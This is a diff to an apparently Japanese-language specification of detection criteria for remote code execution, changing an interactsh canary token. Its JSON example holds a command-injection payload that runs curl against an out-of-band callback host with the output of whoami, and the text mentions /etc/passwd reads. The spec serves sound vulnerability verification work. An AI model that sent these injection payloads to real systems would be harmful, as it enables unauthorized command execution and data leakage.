@@ -10,14 +10,14 @@ description: Remote Code Execution の機械的判定基準
 
 ```json
 {
-  "interactsh_session": "bbrce7x2.interactsh.com",
-  "canary_token": "bbrce7x2",
+  "interactsh_session": "nzrce7x2.interactsh.com",
+  "canary_token": "nzrce7x2",
   "baseline": {
     "request": {"method": "POST", "url": "/render", "body": {"input": "hello"}},
     "response": {"status": 200, "timing_ms": 180}
   },
   "oob_probe": {
-    "payload": "; curl bbrce7x2.interactsh.com/$(whoami) ;",
+    "payload": "; curl nzrce7x2.interactsh.com/$(whoami) ;",
     "response": {"status": 200},
     "callbacks_received": [
       {"type": "HTTP", "path": "/root", "source_ip": "<TARGET_IP>", "delta_s": 0.8}
@@ -60,7 +60,7 @@ description: Remote Code Execution の機械的判定基準
   - `/root:x:0:0:/m` (cat /etc/passwd 出力)
 - **false_positive_guards**:
   - baseline.response.body にこれらのパターンが含まれない
-  - ランダム canary を含めたコマンド (`echo bbrce7x2`) が body に reflect されること
+  - ランダム canary を含めたコマンド (`echo nzrce7x2`) が body に reflect されること
 
 ### signal-c: timing_based_blind_rce
 - **evaluator**: `timing_delta`
@@ -77,7 +77,7 @@ description: Remote Code Execution の機械的判定基準
 
 ### signal-r1: sanitized_output
 - **evaluator**: `body_grep`
-- **criterion**: payload が escape されて literal として出力 (例: `; curl bbrce7x2.interactsh.com ;` がそのまま response に表示されるだけで実行されていない)
+- **criterion**: payload が escape されて literal として出力 (例: `; curl nzrce7x2.interactsh.com ;` がそのまま response に表示されるだけで実行されていない)
 
 ### signal-r2: sandboxed_runtime
 - **evaluator**: `body_grep`
